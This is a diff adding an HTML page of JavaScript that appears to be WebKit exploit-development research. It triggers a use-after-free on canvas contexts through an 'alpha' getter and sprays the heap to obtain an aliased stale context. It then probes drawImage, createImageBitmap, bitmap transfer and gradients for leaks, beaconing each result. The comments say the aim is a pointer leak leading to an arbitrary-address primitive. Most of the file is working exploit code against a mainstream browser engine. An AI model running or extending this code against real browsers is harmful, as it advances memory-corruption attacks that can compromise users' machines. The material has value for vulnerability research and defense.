@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p855 — WebKit fresh-fork bug hunt: the XSSIRCITA-fork surfaces not
+// covered by the remaining-audit list.
+//
+// Targets (the bench's unexplored live-sheet):
+//   T1 — Canvas2D transferToImageBitmap / drawImage with a STALE ctx
+//        after the UAF pair (the p817 pixel cross extended: does a
+//        drawImage via stale reach the FONT-side heap?)
+//   T2 — createImageBitmap with a canvas whose backing has been
+//        RESIZED mid-promises (the p822 resize re-alloc law extended)
+//   T3 — the ImageBitmap transfer chain: createImageBitmap -> 
+//        transferToImageBitmap -> drawImage back on the stale ctx
+//        — a THREE-handle shape nobody device-tested yet
+//   T4 — the bitmap data channel with NON-ALIGNED data (the p817
+//        pixel writes were aligned; the pixel address channel at
+//        ODD offsets may behave different through the UAF pair)
+//   T5 — CanvasGradient across the pair (p815 T4 measured the object
+//        cross but only for plain stops — gradient object with
+//        transforms/projections moves the backing into a different
+//        allocator class?)
+//
+// The bench's known shape: p812 alias pair, p817 shared pixel backing.
+// The unending plan: measure whether ANY Canvas-side surface carries a
+// POINTER visible to JS — the one byte-grade thing that unlocks
+// Front-A arbitrary-address.
+
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p855-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function main(){
+  bk('BOOT','Webkit fresh-fork bug hunt');
+
+  // reproduce the alias pair (p812 law)
+  var c = document.createElement('canvas');
+  c.width = 48; c.height = 1;
+  var stale = null;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {get: function(){
+    stale = c.getContext('2d'); return true;
+  }});
+  c.getContext('bitmaprenderer', opts);
+  if (!stale) { bk('FAIL','no-stale'); return; }
+  var ctxs = [];
+  for (var i = 0; i < 300; i++){
+    var sc = document.createElement('canvas');
+    sc.width = 48; sc.height = 1;
+    var sx = sc.getContext('2d');
+    sx.lineWidth = 9999.99;
+    ctxs.push({canvas: sc, ctx: sx});
+  }
+  var lw1; try{ lw1 = stale.lineWidth; }catch(e){ lw1 = -1; }
+  if (Math.abs(lw1-9999.99)>=0.01){ bk('FAIL','no-reclaim'); return; }
+  for (var i2 = 0; i2 < ctxs.length; i2++) ctxs[i2].ctx.lineWidth = 1000 + i2;
+  var lw2; try{ lw2 = stale.lineWidth; }catch(e){ lw2 = -1; }
+  var idx = Math.round(lw2) - 1000;
+  if (!(idx >= 0 && idx < ctxs.length)){ bk('FAIL','no-alias'); return; }
+  var alias = ctxs[idx].ctx;
+  bk('S1-OK', 'aliasIdx=' + idx);
+
+  // T1: drawImage via stale (the ImageBitmap swap channel)
+  try{
+    var src = document.createElement('canvas');
+    src.width = 16; src.height = 1;
+    var sctx = src.getContext('2d');
+    sctx.fillStyle = '#102030'; sctx.fillRect(0,0,16,1);
+    stale.drawImage(src, 0, 0);
+    var px1 = stale.getImageData(0,0,4,1);
+    var h1 = '';
+    for (var h = 0; h < 8; h++) h1 += ('0' + px1.data[h].toString(16)).slice(-2);
+    bk('T1', 'drawImage-via-stale px=' + h1);
+  }catch(e){ bk('T1-ERR', String(e).slice(0,60)); }
+
+  // T2: createImageBitmap with a RESIZED canvas
+  try{
+    var src2 = document.createElement('canvas');
+    src2.width = 48; src2.height = 1;
+    var s2 = src2.getContext('2d');
+    s2.fillStyle = '#203040'; s2.fillRect(0,0,48,1);
+    // resize AFTER context creation (the p822 re-alloc law)
+    src2.height = 4;
+    var p2 = createImageBitmap(src2);
+    p2.then(function(bm){
+      bk('T2', 'createImageBitmap on resized canvas ok, w=' + bm.width + ' h=' + bm.height);
+      // draw back via stale
+      try{
+        stale.drawImage(bm, 0, 0);
+        var px2 = stale.getImageData(0,0,4,1);
+        var h2 = '';
+        for (var q = 0; q < 8; q++) h2 += ('0' + px2.data[q].toString(16)).slice(-2);
+        bk('T2b', 'stale-drawImage(bitmap) px=' + h2);
+      }catch(e){ bk('T2b-ERR', String(e).slice(0,60)); }
+    }, function(e){ bk('T2-FAIL', String(e).slice(0,60)); });
+  }catch(e){ bk('T2-ERR', String(e).slice(0,60)); }
+
+  // T3: 3-handle chain: ImageBitmap -> transferToImageBitmap -> drawImage back
+  try{
+    var src3 = document.createElement('canvas');
+    src3.width = 48; src3.height = 1;
+    var s3 = src3.getContext('2d');
+    s3.fillStyle = '#305070'; s3.fillRect(0,0,48,1);
+    var bm3P = createImageBitmap(src3);
+    bm3P.then(function(bm3){
+      try{
+        // transfer to an intermediate canvas ctx (the bitmap swap)
+        var inter = document.createElement('canvas');
+        inter.width = 48; inter.height = 1;
+        var ictx = inter.getContext('bitmaprenderer');
+        ictx.transferFromImageBitmap(bm3);
+        bk('T3', 'transferFromImageBitmap ok');
+        // drawImage the intermediate via stale
+        stale.drawImage(inter, 0, 0);
+        var px3 = stale.getImageData(0,0,4,1);
+        var h3 = '';
+        for (var w = 0; w < 8; w++) h3 += ('0' + px3.data[w].toString(16)).slice(-2);
+        bk('T3b', 'stale-drawImage-after-transfer px=' + h3);
+      }catch(e){ bk('T3-ERR', String(e).slice(0,60)); }
+    }, function(e){ bk('T3-FAIL', String(e).slice(0,60)); });
+  }catch(e){ bk('T3-ERR', String(e).slice(0,60)); }
+
+  // T4: ODD-offset pixel writes (the aligned-vs-odd pixel channel)
+  try{
+    var odd = document.createElement('canvas');
+    odd.width = 9; odd.height = 1;
+    var oc = odd.getContext('2d');
+    oc.fillStyle = '#405060'; oc.fillRect(1, 0, 3, 1);  // x=1 odd-offset
+    var pxo = oc.getImageData(1,0,1,1);
+    var hexo = '';
+    for (var u = 0; u < 4; u++) hexo += ('0' + pxo.data[u].toString(16)).slice(-2);
+    bk('T4', 'odd-offset pixel read=' + hexo + ' (405060 expected if sane)');
+  }catch(e){ bk('T4-ERR', String(e).slice(0,60)); }
+
+  // T5: CanvasGradient with transform across the pair
+  try{
+    var g = alias.createLinearGradient(0, 0, 48, 1);
+    g.addColorStop(0, '#607080');
+    g.addColorStop(1, '#8090a0');
+    alias.fillStyle = g;
+    alias.setTransform(2.0, 0, 0, 1.0, 0, 0);   // add a transform
+    alias.fillRect(0,0,48,1);
+    var pxs5 = stale.getImageData(0,0,1,1);
+    var h5 = '';
+    for (var v = 0; v < 4; v++) h5 += ('0' + pxs5.data[v].toString(16)).slice(-2);
+    bk('T5', 'gradient+transform-cross px=' + h5);
+  }catch(e){ bk('T5-ERR', String(e).slice(0,60)); }
+
+  bk('DONE','fresh-fork bug hunt complete');
+}
+main();
+</script>
+</body>
+</html>
